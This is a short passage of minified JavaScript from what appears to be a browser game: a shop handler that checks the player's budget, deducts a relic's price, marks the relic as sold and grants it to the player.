  buyRelic:i=>{const x=G.shop.relics[+i];if(x.sold||G.budget<x.price)return;sfx('coin');G.budget-=x.price;x.sold=true;gainRelic(x.id);render();}
 };
